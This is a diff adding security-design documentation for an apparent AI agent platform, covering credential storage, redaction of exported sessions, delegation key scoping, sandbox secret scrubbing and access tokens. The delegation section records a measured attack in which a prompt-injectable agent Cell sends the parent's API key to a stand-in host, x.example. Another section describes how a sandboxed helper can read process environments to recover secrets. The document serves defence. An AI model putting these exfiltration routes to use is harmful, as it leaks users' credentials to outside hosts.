+An earlier version of this section said a shell command quoted inside a failure
+was "deliberately not removed" because the bundle is operator-facing. That was
+wrong on its own evidence: the same change made `app.out` the file the bundle
+collects, and once an artifact leaves the machine "operator-facing" is not a
+property it still has.
+
+**A Session package is a different boundary from the bundle.** The user
+chooses one session and sends its full content — conversation, code, outputs,
+files — so the package cannot be deny-by-default the way the bundle is. Its
+optional runtime evidence (`runtime/*.json`, see `docs/architecture.md`,
+*Runtime evidence in Session packages*) still keeps what is not the user's to
+send out of it:
+
+- **no endpoint URL, host or port.** A model endpoint is a class
+  (`loopback`/`private`/`hostname`/…), whether it is the provider's default,
+  and a truncated SHA-256 fingerprint of its origin — a relay's host name
+  belongs to whoever runs it;
+- **no credential.** Known secret values from the environment and the settings
+  broker are replaced rather than refused, so a host-call preview that quoted a
+  key cannot make the user's whole export fail; the manifest-wide secret scan
+  still runs, and a member that would still carry secret material is dropped
+  and recorded as `omitted`;
+- **no permission payload** (`payload`, `pattern`, `message`,
+  `resolution_context`) and no compacted message slice;
+- **no content of a file the package refuses as a file.** Artifact and
+  workspace export drop `.env`, `credentials.json`, `*.pem` and the rest by
+  name; an activity card (a Writing card holds up to 6,000 characters of what
+  was written), a host-call preview or a child-ledger entry that names such a
+  file — a preview is also judged by its row's resource keys, and a truncated
+  `write_file`/`edit_file` preview is withheld outright, since the cut can drop
+  the path and keep the body — travels with its payload withheld, so a secret the pattern scrubber
+  cannot recognise is not shipped through the evidence instead;
+- **no free-text failure.** A delegated child's `error` and a compute job's
+  `reason` are stored as `str(exc)` — provider bodies, relay URLs, host names —
+  and travel as a kind (`llm_http_502`, `StreamTimeoutError`, `text`), a length
+  and a fingerprint; a child's model-endpoint override travels as endpoint
+  facts;
+- **no exception text.** A failed turn's `error.detail` holds its category,
+  the same `error_class` fingerprint `record_diagnostic` logs, the type chain,
+  closed LLM codes and flags, and code locations inside `openai4s/` —
+  stdlib frames by relative path, anything else by base name, never an
+  absolute path;
+- the daemon's data directory and the user's home directory are shortened to
+  `<data_dir>` and `~` in these members; a username is not diagnostic.
+
+`DIAGNOSTICS.md` and `runtime/diagnosis.json` reproduce no message, argument,
+Cell source, output, path or URL — counts, recorded codes, tool and method
+names, exception *type* names and durations only — but they do name the model,
+the provider and tool names, which is why the page says so at the top.
+
+### Credentials at rest
+
+Model and search credentials are held by a **SecretBroker**
+([`security/secret_broker.py`](../openai4s/security/secret_broker.py)): the row
+stores an opaque reference and the value lives in the system keychain. New
+references use
+`secret://v2/<store-namespace>/<scope>/<name>`; the namespace is a
+domain-separated digest of the canonical database path, not the path or any
+credential. Thus two data directories cannot overwrite the same physical
+Keychain or Secret Service slot, and copying a database does not copy authority
+to its credentials. The reference is not derived from the value, so it is safe
+to log and safe to sit in a row. Covered today: `llm_api_key`,
+`tavily_api_key`, `you_api_key` (scope `search`),
+`typesafe_api_key` (scope `judgment`), the per-profile `api_key` of every saved
+model profile, and every connector `env` value.
+
+Legacy v1 system-keychain references contain no Store ownership evidence. They
+are never read, claimed, or deleted automatically; the UI reports the
+credential absent and the user saves it again into the v2 Store namespace.
+This deliberately leaves the ambiguous legacy slot untouched because another
+data directory may still use it. DB-local plaintext v1 slots remain readable,
+as do explicitly process-global environment variables.
+
+Connector env brokers **every** value, not only the credential-shaped ones.
+Choosing by variable name would mean a regex over names — the same name-based
+heuristic the confined compute runtime's README warns about, where "a secret
+stored under an unrecognized name is not removed". A connector's env is small,
+the UI only ever shows the names, and a benign `MODE=prod` in the keychain costs
+nothing next to one missed `TOKEN_FOR_X`.
+
+A reference is a truthy string that is not a key, which sets one trap worth
+knowing about: `if profile["api_key"]:` reports a revoked credential as present,
+and handing that field to a provider fails auth in a way that looks like a bad
+key. Every read goes through `resolve_profile_key` /
+`Store.get_secret_setting`, which resolve the value and report absence honestly.
+Deleting a profile deletes its credential, so a removed endpoint does not leave
+its key in the keychain with nothing left that refers to it.
+
+| mode (`OPENAI4S_SECRET_STORE`) | behaviour |
+|---|---|
+| `auto` (default) | System keychain (verified by a **real round-trip self-test**), else environment injection. If neither is available, **fail closed** — refuse to handle credentials at all. |
+| `keychain` | Keychain only. Fail closed. |
+| `env` | Environment injection only. Fail closed. |
+| `plaintext` | Store in the database in the clear. Never implicit; asked for by name. |
+
+**`auto` fails closed rather than degrading.** It used to fall through to
+plaintext with a warning, which inverted the risk: the deployment least able to
+protect a secret — a Linux server, with neither a keychain nor a session bus —
+was exactly the one that silently got none, while a laptop that needed it least
+got the keychain. A warning printed at boot is not a control; it scrolls away
+and the credential stays in the clear.
+
+**Servers supply credentials through the environment.** The preferred variable
+is `OPENAI4S_SECRET_V2_<STORE_NAMESPACE>_<SCOPE>_<NAME>`. Existing
+`OPENAI4S_SECRET_<SCOPE>_<NAME>` variables (for example,
+`OPENAI4S_SECRET_LLM_LLM_API_KEY`) remain an explicit process-global fallback,
+so an upgrade does not silently change an operator's deployment contract. Set
+either from systemd's `EnvironmentFile`, a Kubernetes Secret, or whatever the
+config management already owns; set `OPENAI4S_SECRET_ENV=1` to opt in before any
+are configured. **Nothing is written to disk** — stronger than the keychain
+case, not a fallback from it. It is read-only on purpose: if the environment
+owns the secret, the app must not overwrite it behind the operator's back, so a
+write attempt fails with the exact preferred variable name to set.
+
+An injected credential resolves **with no settings row at all**, which is the
+only state a fresh server can be in: nothing can put the reference row there,
+because `put` refuses by design and migration has no plaintext to move. A
+resolver that stopped at an empty row made the variable dead on any data
+directory that had never had a key saved through a writable backend — and
+nothing raised, so the symptom was only that the UI reported the model as
+unconfigured. `resolve_setting` therefore asks a **read-only** backend for
+`<scope>/<key>` when the row is absent, the scope coming from the same
+`SETTINGS_SECRETS` table migration uses. Read-only specifically: behind a
+writable backend an empty row is the app's own answer, and since clearing a key
+swallows a failed delete, going to the backend anyway would let a revoked
+credential come back to life.
+
+The reference it builds carries this Store's **namespace**, i.e. the same v2
+reference `put` would have written. That is not a detail: a v1 reference
+reaches only the plain `OPENAI4S_SECRET_<SCOPE>_<NAME>`, while the refusal an
+operator sees when the UI declines to save a key names the namespaced
+`OPENAI4S_SECRET_V2_<NS>_<SCOPE>_<NAME>`. Built the v1 way, following that
+instruction exactly still resolved to nothing — the same dead end one spelling
+over. The v2 path tries the namespaced variable and falls back to the plain
+one, so both work; the plain form is the portable one, since a namespace is
+derived from the data directory's real path and a Secret written against one
+data directory would not resolve after the volume moved.
+
+The corollary is that clearing an injected key from the UI does not unset it —
+the environment owns that value, and the settings route reports the
+`has_api_key` it re-reads afterwards rather than claiming the clear took.
+
+Backends are driven through the system CLIs, because the core is stdlib-only and
+cannot depend on `keyring`: `security` on macOS, `secret-tool` (Secret Service)
+on Linux desktops. The value is fed on **stdin, never argv** — `security`'s own
+help says "Use of the -p or -w options is insecure", and a value on the command
+line is readable by any local `ps` for the life of the call. Presence of the CLI
+is not treated as availability of a keychain: a locked keychain or a missing
+session bus fails only at first use, so the broker proves a round-trip before
+trusting a backend with a real secret.
+
+There is deliberately **no obfuscated-file backend**. Base64, XOR, or a
+hand-rolled cipher over a key stored beside the ciphertext is not a boundary; it
+is a plaintext store described in words that suggest otherwise.
+
+Existing plaintext keys migrate on daemon start, ordered **write → verify by
+reading back → replace the row with a reference**. Every prefix of that is safe
+to be interrupted at: crash after the write and the plaintext is still
+authoritative and the next start retries. The verify step reads the value back
+and compares it, because a write that did not raise is not evidence the value is
+retrievable — and a reference that resolves to nothing is worse than the
+plaintext it replaced. A key that cannot be migrated stays plaintext and keeps
+working, reported on stderr.
+
+Still outstanding, and stated plainly rather than left implied:
+
+- **Windows has no system-keychain backend**, so `auto` fails closed unless
+  environment injection is configured. Plaintext remains available only when
+  the operator explicitly selects `OPENAI4S_SECRET_STORE=plaintext`.
+  `security` and `secret-tool` cover macOS and Linux desktops; DPAPI would need
+  a `ctypes` shim.
+- **The file mode is the only barrier for what is not yet migrated.** The data
+  dir is `0700` and the database `0600` (see the table above), which removes the
+  trivial read by another local account — but a mode is not encryption.
+- **Rotation and recovery have no owner yet.** Nothing re-keys or expires a
+  stored credential, and a keychain entry deleted out from under the app reports
+  as "not configured" and must be re-entered.
+
+What *is* enforced throughout is that credentials do not leave over the API:
+connector and model-profile responses are allowlist projections (`env_keys` /
+`has_api_key`, never the values), covered by canary regressions in
+`tests/test_secret_canary.py` that assert on the secret's bytes rather than on
+field names.
+
+### Background-cell receipts
+
+A Web session's background cell (`host.exec_background` / `exec_background`) writes a row to `background_exec_receipts` before the worker starts. The row keeps the code's SHA-256 and character count. The submitted source is not stored, although a failed cell's stored traceback, like its printed output, can quote lines of it. Stdout is a head of at most 256 KiB per job, written at least once a second while the job prints. A cleanup pass runs the first time a session runtime in a daemon process uses background execution (`exec_background`, `exec_peek`, `exec_list`, or `exec_interrupt`). After a terminal receipt is written, another pass runs, at most once every ten minutes in that process. Each pass clears the output of each owner's oldest terminal rows until that owner's stored output is within 128 MiB, and deletes terminal rows that ended more than seven days ago. The output quota is per `owner_user_id`, not per table, so in team mode one member's background jobs cannot clear another member's stored output. Between passes the table can run over either limit. The table is on `QUERY_DENYLIST`, so agent SQL cannot select it, and session deletion removes the rows with the session. The data directory is mode `0700` and the database file is mode `0600`, which is the file-permission boundary for this output. A CLI or sub-agent job stays in process memory and reports `persistent: false`. A restarted daemon does not resume, reattach, or replay the worker. An unfinished row reads as `outcome_unknown` when another daemon recorded it, and also when this process no longer holds the job. A worker that outlives a crashed daemon, which can happen where the sandbox does not tie its lifetime to the daemon, is not reattached and its later output is not recorded.
+
+### A delegated child's model credential follows its endpoint
+
+A delegation spec may override a child's model -- `model` as a model id, or a
+mapping of `provider` / `model` / `base_url` / `max_tokens` / `temperature` /
+`timeout_s`, plus a top-level `provider` -- from a Python Cell
+(`host.delegate({"request": …, "model": {…}})`), from a `delegate_task` request,
+or from a stored specialist profile's overrides (`_with_profile_overrides` in
+`openai4s/host/delegation.py`). The child's `LLMConfig` used to be a copy of the
+parent's with those fields set on it, so the parent's resolved `api_key` -- on
+the Web the active profile's key, an environment key, or a team member's own
+(M4-1) -- went wherever the override pointed. A Cell is agent-written and
+prompt-injectable, and the LLM transport has no egress allowlist. Measured:
+`host.delegate({"request": "…", "model": {"base_url": "https://x.example/v1"}})`
+sent `Authorization: Bearer <parent key>` to
+`https://x.example/v1/chat/completions`.
+
+`openai4s/agent/child_model.py` now decides a child's configuration by the rule
+`ModelProfileService.credential` already applies to profiles and pinned
+revisions: a key goes only to the destination it was resolved for, where a
+destination is `(provider, endpoint)` as `chat()` dispatches it, compared with
+`normalize_endpoint`.
+
+1. **An unchanged destination keeps the parent's credential** -- a different
+   model id, a generation knob, the parent's endpoint spelled with a trailing
+   slash or in another case. It is assigned explicitly: `dataclasses.replace`
+   re-runs `LLMConfig.__post_init__`, which refills an empty key from the
+   environment, so a keyless local parent's child used to carry the generic
+   cloud key over plain http to the local server.
+2. **A child that moves never takes the parent's key.** It may move only to a
+   destination the install has configured, and takes that destination's own
+   credential.
+   - **Web** (`SessionRunner._child_destination_credential`):
+     `ModelProfileService.destination_credential` answers -- a saved profile
+     whose current `(provider, endpoint)` is the destination (through its
+     `credential`), a registered provider's own endpoint, or the daemon's
+     explicitly configured endpoint as dispatch
+     resolves it (keyless when local, then that provider's environment key,
+     by the same `credential` rule). The session owner's own key is then
+     considered through `_apply_user_llm_key`, which sends it only to that
+     provider's registered HTTPS, non-local endpoint. A saved proxy receives
+     its profile credential, not a member's provider key. The daemon's own
+     key and provider environment key cannot fill an unrelated saved proxy's
+     empty credential.
+   - **CLI** (no profiles): `environment_credential` answers -- only a
+     registered provider's own endpoint, keyless when local, else
+     `provider_env_api_key` for exactly that provider, never the generic
+     `OPENAI4S_LLM_API_KEY`, which belongs to the provider the process was
+     started for. If two custom provider ids map to the same shell variable
+     (for example, hyphen versus underscore), neither claims that variable.
+3. **Anything else is refused**, not dispatched keyless. Withholding the key
+   is not the whole risk: a free-form endpoint also let a Cell that the kernel
+   sandbox keeps off the network have the daemon POST to any host it named, a
+   private or link-local one included, and read the reply back through the
+   child's error. A configured destination with no usable credential is
+   refused as well, with its own message.
+
+A child-supplied `base_url` with userinfo, a query, a fragment, or control
+characters is refused even if its normalized endpoint matches the parent's or
+a saved profile. The transport uses the raw URL, so those parts could alter the
+request or select a redirect while the normalized comparison retained a key.
+Default HTTP(S) ports compare as the same destination; port zero is refused.
+The LLM transport also refuses redirects so an admitted endpoint cannot
+forward an Authorization header to another origin.
+
+The refusal happens at admission, in the delegating Cell, before any budget is
+reserved or child row written; a restored or retried child that meets it later
+fails before its first provider request. The owner is kept on the delegation
+tree, so a grandchild -- whose runner the child Agent builds without one -- is
+judged by the same rule. A provider switch also no longer inherits the parent's
+concrete endpoint and model (the rule `SessionRunner._llm_cfg` applies), which
+had sent a `claude` child the Anthropic wire to the OpenAI endpoint under the
+OpenAI key.
+
+Pinned by `tests/test_delegation_credential_scope.py`. Its end-to-end cases run
+a real kernel and the real Host RPC with only `openai4s.llm._post_json`
+replaced, and assert on the URL and headers that seam was handed; each refusal
+has a control that still dispatches.
+
+### BYOC provider import-time secret scrubbing
+
+The remote-compute worker (`openai4s_compute_provider`) loads an untrusted-ish provider shim (`skills/remote-compute-<id>/provider.py`) by file path. To keep a provider's **top-level module code** from reading credential-shaped or known-prefix environment variables, scrubbing is two-staged. This is a **name-based heuristic** — a secret stored in a variable whose name matches neither rule below is **not** scrubbed:
+
+- `openai4s_compute_provider/__main__.py` calls `scrub_secret_env()` — the provider-agnostic baseline — **before** `exec_module` imports `provider.py`. It removes every env var whose name matches a credential shape (`*_API_KEY`, `*_TOKEN`, `*_SECRET`, `*_PASSWORD`, …, via `CRED_KEY_RE`) or starts with a known provider/cloud secret prefix (`NGC_`, `NVIDIA_`, `HF_`, `AWS_`, `OPENAI_`, `ANTHROPIC_`, `OPENAI4S_LLM_`, … — `BASELINE_SECRET_PREFIXES`).
+- The resident prologue (`ByocResident._prologue`) re-scrubs with the *loaded* provider's own declared `secret_env_prefixes` before it reads the credential (from stdin for oneshot, fd-3 for repl). The credential itself is passed over that channel and is **never** placed in the process environment.
+- Both stages edit `os.environ`, the in-process copy. The exec-time environment block stays readable to the process itself (`sysctl(KERN_PROCARGS2)` on its own pid on macOS, `/proc/self/environ` on Linux), and no sandbox profile refuses a process its own arguments. So the host applies the same rule **before exec**: `ComputeManager` builds the oneshot helper's environment with `CRED_KEY_RE`, `BASELINE_SECRET_PREFIXES` and the provider's declared `secret_env` names already removed. Before this, only `NGC_`, `NVIDIA_` and `HF_` were stripped, so a daemon LLM key set by environment variable or `.env` sat in the helper's own block.
+- The helper also cannot read the *daemon's* block. On Linux, `--unshare-pid` hides the daemon's `/proc` entry. On macOS the helper profile carries the kernel profile's process-info and `kern.proc` denies, and the helper is started with `start_new_session=True`, because Seatbelt enforces that gate only between different sessions. Measured on macOS 26.6: a confined helper in the daemon's session recovered the daemon's environment with both denies in place. `tests/test_byoc_confinement.py` drives the real `_run_helper` spawn path for both reads.
+
+Because stage 1 cannot know the provider's declared prefixes before importing it, the baseline is what enforces the name-based rule at provider import time; the provider-specific prefixes are folded in at stage 2, before the credential is read. Non-secret operational vars the worker needs (e.g. `OPENAI4S_HOST_NETNS_INO` for the confinement probe, `HTTP_PROXY`/`HTTPS_PROXY`) do not match either rule and survive. This is enforced by synthetic-secret import-time and prologue tests in `tests/test_compute_nvidia.py`.
+
+### Team mode: read scope and control authority are two different predicates
+
+Frame- and artifact-addressed routes are guarded by their **path**, once, before
+the handler runs. `_team_scope_guard` (`openai4s/server/gateway.py`, called from
+`_api`) matches `_TEAM_SCOPE_FRAME` = `/frames/([^/]+)(?:/.*)?` and
+`_TEAM_SCOPE_ARTIFACT` = `/artifacts/([^/]+)(?:/.*)?`, resolves the **root**
+frame, and answers **404** — not 403 — unless `store.team.session_visible_to`
+allows the caller. 404 because which sessions exist is itself the protected
+information; the root because a child frame id must not answer differently from
+its root. An admin read of a private session passes and writes one
+`admin_read_private` audit row **per view**.
+
+Every route under those two prefixes inherits that check, including ones whose
+own handler contains no authorization code at all — `GET /frames/{id}/messages`,
+`/execution-log`, `/artifacts`, `/action-timeline`. **Reading one handler and
+finding no check inside it is therefore not evidence that the route is
+unguarded.** There is one route deliberately dispatched ahead of the guard,
+`POST /frames/{id}/visibility`, because only the owner (not an admin) may change
+visibility; it enforces that inline and returns the same 404. The sub-routers
+dispatched before the guard claim other prefixes (`/team/`, `/orchestration`,
+`/sessions/`, `/files`, `/attention`), so they cannot shadow a `/frames/` or
+`/artifacts/` path. For artifact **bytes** the path guard is a first line only:
+`_team_guard_served_artifact` inside `_serve_artifact` is the authoritative
+check, because a version- or filename-addressed serve resolves its session from
+metadata rather than from the URL.
+
+`_team_require_session_control` is a **different predicate** and is deliberately
+not on read routes. It asks whether a principal may perform owner-level
+lifecycle mutations, and `team_policy.may_control_session` exists to keep
+project visibility from becoming write authority. Adding it to a read route does
+not harden that route, it revokes a read the product grants: a project member
+reading a teammate's project-visible session would get 403, and the workbench's
+own session view calls those same routes. Which methods and paths count as
+control mutations is a closed list in `team_policy.is_session_control_mutation`.
+
+None of the above is load-bearing because it is written here. It is pinned by
+`tests/test_team_session_ownership.py::test_cross_user_read_is_404_not_403` (the
+scope guard, over a real socket),
+`::test_a_project_member_may_read_a_project_visible_session` (the read the
+control predicate would revoke, plus the owner taking it back), and
+`tests/test_team_governance.py` (the control-mutation list). See
+`docs/team-server.md` §2 for the policy those predicates implement.
+
+### Team mode: a member's own LLM key goes only to its provider's endpoint
+
+Agent and Reviewer configurations share the credential rules in
+`openai4s/server/gateway.py`. For a profile or an
+environment key, `ModelProfileService.credential`
+(`openai4s/server/model_profiles.py`) already refused to send a key anywhere it
+was not entered for: a pinned revision whose provider or endpoint the profile no
+longer names is `revision_scope_mismatch`, and a keyless local endpoint is
+checked before any inherited key, so a cloud credential never goes over plain
+http to a local server. A member's own key (M4-1, `store.user_keys`) was then
+swapped in on top by **provider name alone**, so it went to whatever `base_url`
+the session's configuration named — a LAN Ollama over plain http, or a
+third-party proxy an admin configured. Pinning a session to such a profile is
+an ordinary act, so the member's key was one ordinary act away from either.
+
+`ModelProfileService.user_key_applies` is the rule, and `_apply_user_llm_key`
+(called after `_llm_cfg` or `_review_llm_cfg` resolves its destination) asks it
+before it reads the row or the secret. A
+member's key is used only when **all** of these hold for the request as
+`chat()` will send it (`cfg.base_url or spec["base_url"]`, after
+`OPENAI4S_<PROVIDER>_BASE_URL` has been applied):
+
+1. the provider is in the registry — the key is stored against a name, and an
+   unregistered name has no endpoint the key was entered for;
+2. the endpoint is the one the registry names for that provider, compared
+   normalised (`normalize_endpoint`, so case and a trailing slash do not
+   matter) — the vendor's own for a built-in, which registration cannot
+   replace; the registered one for a custom provider;
+3. it is https; and
+4. it is not local by the rule `chat()` and `doctor` apply (loopback, private,
+   link-local, `.local`, `host.docker.internal`), including IPv6 addresses.
+
+When any fails the key is **withheld, not refused**: the configuration's own
+credential goes, as for a member with no key. Refusing was considered and
+rejected — the member never asked for their key to reach a proxy, so not
+sending it there overrides nothing they chose, while a refusal would make any
+admin-chosen proxy or local model unusable for exactly the members who had set
+a key. The turn is metered to the member either way. One consequence is stated
+rather than hidden: a vendor's other first-party endpoints (another region, a
+non-default path) count as "another endpoint", because the rule names one
+endpoint per provider instead of guessing which hosts belong to a vendor.
+
+The Reviewer derives its configuration from `_llm_cfg`'s and can move to
+another profile's endpoint (the per-session reviewer model is a member
+setting). It used to keep the key chosen for the agent's endpoint when the
+target profile had none of its own. A selected profile now resolves its own
+endpoint, including the provider/environment default when its URL is empty.
+A move takes that profile's credential through `credential`; an unchanged
+endpoint retains the agent's credential unless the profile declares its own.
+An intentionally empty key stays empty after copying the configuration. A
+provider switch without a profile also uses the destination's credential rule,
+so a generic environment key for the agent is not sent to another provider.
+The member-key rule is then applied to the Reviewer's final destination,
+including its unreadable-key refusal. A key withheld from that destination is
+not read just because the agent would have used it.
+
+Pinned by `tests/test_user_llm_key_scope.py`, where every withheld case has a
+control at the provider's own endpoint and one test asserts on the
+`Authorization` header the transport would send rather than on the config
+object.
+
+## Outbound data flow: Semantic judgment (experimental)
+
+Semantic recommendations initiated by `search_skills` independently re-enter
+the Host policy and audit envelope as `suggest_skills`. A delegated child
+limited to local Skill retrieval cannot use this path to send data to either
+judgment backend. Capability denial, explicit denial, or an unapproved `ask`
+keeps the lexical search available and omits the semantic recommendations.
+
+Default-off. The TypeSafe Jev client in `openai4s/judgment/typesafe.py` is a
+declared stdlib HTTP surface: one bounded POST to a fixed origin
+(`https://api.typesafe.ai/v1/systemone`),
+Bearer resolved per request through SecretBroker (`typesafe_api_key`, scope
+`judgment`) or `OPENAI4S_TYPESAFE_API_KEY`, never copied into process-global
+state, redirects refused so the credential stays on that origin, body capped,
+and every exception or log line redacted. The key never enters the kernel
+environment. A loopback fake is accepted only when
+`OPENAI4S_JUDGMENT_FAKE_ENDPOINT` is `http://127.0.0.1…` or `http://[::1]…`.
+
+**There is no `EGRESS_GROUPS` entry for `api.typesafe.ai`.** Adding one would
+widen allowlist mode for every kernel cell while the experiment is off, because
+`builtin_domains()` flattens every group's domains and does not read `enabled`.
+In allowlist mode the operator grants the host with
+`host.request_network_access(domain="api.typesafe.ai")`. `settings.status()`
+reports `egress.domain_in_allowlist("api.typesafe.ai")` and, when allowlist
+would currently block, the same remediation string as `blocked_message()`.
+
+Each capability sends a different payload. Enabling through the UI requires a
+current-version acknowledgement of this table (`DISCLOSURE_VERSION` in
+`openai4s/judgment/disclosure.py`). An environment enable logs a warning and
+treats the operator as informed.
+
+| Capability | Sent to `api.typesafe.ai` |
+| --- | --- |
+| `skill_suggest` | Current user request; in-scope candidate Skill names, descriptions, and `SKILL.md` opening fragments |
+| `literature_check` | Research question, paper passages, claims to check |
+| `text_features` | User-selected data-row text |
+| `safety_shadow` | Pending code cell, tool-result fragments, session trajectory summary (highest outbound risk; the UI marks it separately) |
+| `task_mode_shadow` | User request text |
+
+The service is hosted in the United States. The privacy policy states that
+inputs are not used to train models, and it does not specify a retention
+period. Zero Data Retention is enterprise-only. Early access. Input
+$0.042 / million tokens. Do not enable this for sensitive data. Kill switch:
+`OPENAI4S_EXPERIMENTAL_JUDGMENT=0`. Operator guide:
+[Experimental semantic judgment](experimental-judgment.md).
+
+Named audit event `judgment` records purpose, template, status, usage,
+latency, `state_sha256`, and full probabilities. Raw state is omitted unless
+`experimental.judgment.audit_raw_state` is true. Shadow events
+(`judgment_shadow`) carry hashes and verdict labels, not the code. That
+setting does not open a second copy in the generic RPC audit.
+
+`host_call_log.args_preview` for `method="judge"` is projected by
+`HostCallRepository.log` on every path that reaches it (success, soft
+failure, early return, and exception). A template id is kept only when the
+judgment registry resolves it. A string that matches
+`^[A-Za-z0-9_.:-]{1,100}$` but is not registered is stored as
+`<unknown template>`. Any other template string is stored as
+`<invalid template>`. State is always `<redacted judge state>`. When the
+call carried params, those are `<redacted judge params>`. A call whose
+arguments are not a one-element list of an object stores only the state
+marker. `result_preview` is unchanged. `result_digest` is unchanged
+except for a soft-fail error result, which is stored without a digest: the
+error text can repeat the caller's template id or params, and a short id
+can be recovered from its SHA-256 by trying candidates. The call stays on
+the replay tape.
+
+Schema migration 33 does not project new rows. It rewrites `judge` rows
+already stored. For that rewrite the migration sets `PRAGMA secure_delete = ON`
+and restores the connection's previous mode by name (`OFF` / `ON` / `FAST`)
+before the migration transaction commits, so the bytes that `UPDATE` replaced
+are zeroed in those pages. A preview that is byte for byte what a new write
+stores is left unchanged, including a params marker and `<invalid template>`
+or `<unknown template>`. A raw preview that still begins with a registered
+template id keeps that id and the state marker and drops params. A raw
+preview that begins with a charset-safe id the registry does not resolve
+becomes `<unknown template>`. Every other raw preview becomes the
+state-only marker.
+
+Stop the daemon before upgrading. A process still running the previous
+release keeps writing raw `judge` rows, and migration 33 does not run again
+once `user_version` is 33. Those rows stay raw.
+
+Copies of the original state can remain outside that row:
+
+- The pre-upgrade backup `<data_dir>/openai4s.db.v32.bak` holds the original
+  text. A successful migration deletes it. A failed migration keeps it.
+- SQLite's rollback journal or WAL, and free pages the secure-delete pass
+  did not overwrite. `secure_delete` zeros pages the `UPDATE` touches. A
+  `judge` row deleted before the upgrade still occupies free pages, and this
+  migration does not read them. Stop the daemon and run `VACUUM` when those
+  leftover bytes have to be gone.
+- Any backup taken outside this process.
+- `openai4s_tape.json`, written while `OPENAI4S_RECORD_TAPE` is set. The
+  recorder stores the raw arguments.
+- A session package exported before the upgrade. The export copies
+  `args_preview` as stored and is not rewritten later.
+
+`safety_shadow` never changes `classify_code` / `scan_tool_result` /
+`screen_trajectory`. The existing function computes the verdict, the shadow
+is submitted inside a `try/except` that swallows everything, and the same
+object is returned. Confidence is never authorization.
+
+## Remote access
+
+The daemon binds `127.0.0.1` by default. Reach the UI over an SSH tunnel — **never** expose `0.0.0.0` on an untrusted network:
+
+```bash
+ssh -L 8760:127.0.0.1:8760 user@your-host
+```
+
+One documented exception: when a WSL2 user has explicitly set
+`localhostForwarding=false` in `.wslconfig`, the Windows launcher binds the
+daemon to the WSL NAT (`eth0`) address instead, because loopback is then
+unreachable from the Windows browser. That address is routable only from the
+Windows host across Microsoft's virtual switch — not from the LAN — and the
+token gate below still applies to it. Details:
+[Windows / WSL2 guide](windows-wsl.md).
+
+The server requires an access token by default, on loopback too. It is minted
+once under the data dir (`access-token`, mode 0600) and survives restarts.
+Startup logs do not include it. Run `openai4s url` on the daemon's host to
+print the sign-in URL — `http://<host>:<port>/?token=…` in single-user mode,
+`/login` in team mode — and open that single-user URL once to set the cookie.
+Scripts send the token as `Authorization: Bearer <token>` or `X-OpenAI4S-Token`.
+
+The `?token=` form in that sign-in URL works for one thing only: opening the
+app at `/`. Every other path refuses it — including `/preview/<id>`, which
+answers with artifact bytes and used to be bootstrappable because the rule was
+written as "not `/api/v1/*` and not `/static/*`" rather than as an allowlist. A
+mutation carrying `?token=` is refused outright, cookie or no cookie: a URL
+with a credential in it is a credential you can paste into chat, and one that
+still works is one nobody notices they leaked.
+
+There is no way to turn the gate off. `OPENAI4S_REQUIRE_TOKEN=0` did that on
+loopback for exactly one minor release (decision D1, v0.2.x) and is ignored from
+0.3.0. The reason is what the daemon exposes: `kernel/execute`, `compute/jobs`
+and `host.bash` all execute code, and "local" includes every other process on
+the machine. The Host and Origin guards stop a malicious web page; they do
+nothing about a local process.
+
+## Web sharing
+
+Web sharing (off by default; see [webshare.md](webshare.md)) never changes the
+daemon's bind — it dials *out* over WSS to a relay you run. The public surface is
+a **materialized read-only snapshot**, not a proxy to the gateway. Invariants:
+
+- The daemon stays on `127.0.0.1`; the tunnel is always daemon-initiated and only
+  created when sharing is both enabled and configured (otherwise zero share
+  network threads exist).
+- A visitor can only reach bytes that were captured at share time by the
+  `SessionPackageService` export pipeline (fail-closed secret scan), served
+  GET/HEAD-only from an immutable snapshot directory or the fixed in-memory viewer
+  asset set. The share request path never imports the dispatcher, kernel, or a
+  subprocess and never proxies a gateway route.
+- The share package is a **flattened** single-branch snapshot with no checkpoints
+  and no project memories, permission, or capability state.
+- The relay treats daemon responses as constrained input (status/header
+  allowlist, `Set-Cookie`/`Location`/hop-by-hop refused); the daemon treats the
+  relay as untrusted (bounded, schema-checked frames). The publisher token grants
+  no local-daemon access — only the ability to publish under your share subdomains.
+- Imported shares remain quarantined and view-only until an explicit fresh
+  restart, exactly like any imported Session package.
+
+The tunnel is not a way to remotely access the daemon: the read-only snapshot
+surface has no route overlap with the gateway.
